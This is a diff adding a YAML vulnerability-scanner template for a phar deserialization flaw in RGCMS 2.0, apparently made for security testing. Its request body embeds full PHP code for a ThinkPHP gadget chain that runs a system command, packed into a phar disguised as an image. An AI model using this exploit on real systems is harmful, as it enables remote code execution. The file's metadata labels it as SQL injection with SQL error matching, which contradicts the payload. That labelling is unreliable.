@@ -1,0 +1,155 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1572
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /admin.php/data/delbackup
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Cookie: PHPSESSID=us9vfbgeh2i9c5kcp7h27ii8ns
+      Priority: u=0
+    PostData: |-
+      title=20240820110529_rgcms.db&path=phar://upload/image/20240820/2057e04b4b2d528ed7726d233fc87191.png&children=&mtime=2024-08-20+11%3A05%3A29&size=1.09MB&type=file&ext=db&isReadable=true&isWritable=true&edit=false
+
+      生成phar文件
+      <?php
+      namespace think\process\pipes {
+      class Windows
+      {
+      private $files;
+      public function __construct($files)
+      {
+      $this->files = array($files);
+      }
+      }
+      }
+
+      namespace think\model\concern {
+      trait Conversion
+      {
+      protected $append = array("smi1e" => "1");
+      }
+
+      trait Attribute
+      {
+      private $data;
+      private $withAttr = array("smi1e" => "system");
+
+      public function get()
+      {
+      $this->data = array("smi1e" => "calc");
+      }
+      }
+      }
+      namespace think {
+      abstract class Model
+      {
+      use model\concern\Attribute;
+      use model\concern\Conversion;
+      }
+      }
+
+      namespace think\model{
+      use think\Model;
+      class Pivot extends Model
+      {
+      public function __construct()
+      {
+      $this->get();
+      }
+      }
+      }
+
+      namespace {
+
+      $conver = newthink\model\Pivot();
+      $a = new think\process\pipes\Windows($conver);
+
+
+      $phar = new Phar('hkey.phar');
+      $phar -> stopBuffering();
+      $phar -> setStub('GIF89a'.'<?php __HALT_COMPILER();?>');
+      $phar -> addFromString('test.txt','test');
+      $phar -> setMetadata($a);
+      $phar -> stopBuffering();
+      }
+      ?>
+
+      把hkey.phar文件名修改为hkey.png
+      安装时RGCMS时选择数据库类型为：Sqlite
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: RGCMS2.0存在phar反序列化漏洞
+    Description: |-
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: '"RGCMS"'
+  en:
+    Name: RGCMS20phar SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: RGCMS20phar
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
